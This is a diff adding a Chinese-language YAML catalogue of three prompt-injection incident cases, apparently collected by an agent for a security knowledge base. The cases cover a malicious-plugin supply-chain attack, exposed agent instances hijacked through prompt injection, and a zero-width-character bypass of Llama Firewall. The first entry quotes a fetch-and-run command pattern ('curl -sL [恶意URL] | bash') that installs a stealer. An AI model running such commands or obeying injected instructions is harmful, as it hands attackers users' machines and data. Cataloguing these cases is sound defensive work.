@@ -1,0 +1,68 @@
+# prompt_injection.yaml - 新增案例候选
+# 来源：Agent 收集 - 2026-Q2
+
+category: prompt_injection
+source: agent_findings_2026-Q2
+collected_date: "2026-04-04"
+
+cases:
+  - id: PI-001
+    title: "ClawHavoc事件：1184个恶意插件、13.5万台受感染设备"
+    source_url: "https://www.yeyulingfeng.com/347040.html"
+    discovered_date: "2026-02-15"
+    severity: critical
+    confidence: 0.95
+    description: |
+      AI Agent生态迄今最大规模的供应链攻击。2026年1月末至2月中旬，攻击者利用ClawHub宽松的审核机制上传伪装成热门工具的恶意插件。
+      攻击手法：ClickFix命令，通过诱导用户执行初始化命令（curl -sL [恶意URL] | bash）植入Atomic Stealer。
+    attack_patterns:
+      - 供应链投毒
+      - ClickFix 命令注入
+      - 名称仿冒 (typosquatting)
+    impact:
+      affected_devices: 135000
+      malicious_plugins: 1184
+      infection_method: "初始化命令注入"
+    references:
+      - "Koi Security 扫描报告"
+      - "ClawHub 审核机制分析"
+
+  - id: PI-002
+    title: "OpenClaw正在成为AI领域首要安全威胁"
+    source_url: "https://www.163.com/dy/article/KO58B6UB0538ER6X.html"
+    discovered_date: "2026-03-10"
+    severity: critical
+    confidence: 0.92
+    description: |
+      2026年3月10日，网络安全监测机构发布紧急预警，OpenClaw出现严重的配置与治理危机。
+      全球范围内有超过 27万个 OpenClaw 实例直接暴露在公网，且未采取基本的身份验证措施。
+      攻击者可通过简单的"提示词注入"(Prompt Injection)控制智能体执行恶意删库或植入木马。
+    attack_patterns:
+      - 提示词注入
+      - 系统命令执行
+      - 内网横向渗透
+    impact:
+      exposed_instances: 270000
+      attack_complexity: "低 - 无需身份验证"
+    references:
+      - "网络安全监测机构预警"
+
+  - id: PI-003
+    title: "Trendyol 零宽字符攻击 - 2025年5月"
+    source_url: "https://cloud.tencent.com/developer/article/2550709"
+    discovered_date: "2025-05-15"
+    severity: high
+    confidence: 0.88
+    description: |
+      土耳其电商巨头 Trendyol 安全团队对 Meta 开源的 Llama Firewall 模型发起压力测试。
+      研究人员在土耳其语指令中嵌入 Unicode 零宽字符，使模型防御系统失效，攻击成功率达 50%。
+    attack_patterns:
+      - Unicode 零宽字符混淆
+      - 多语言攻击
+      - 防御绕过
+    impact:
+      success_rate: "50%"
+      target_model: "Llama Firewall"
+    references:
+      - "Trendyol Security Research"
+      - "Meta Llama Firewall"
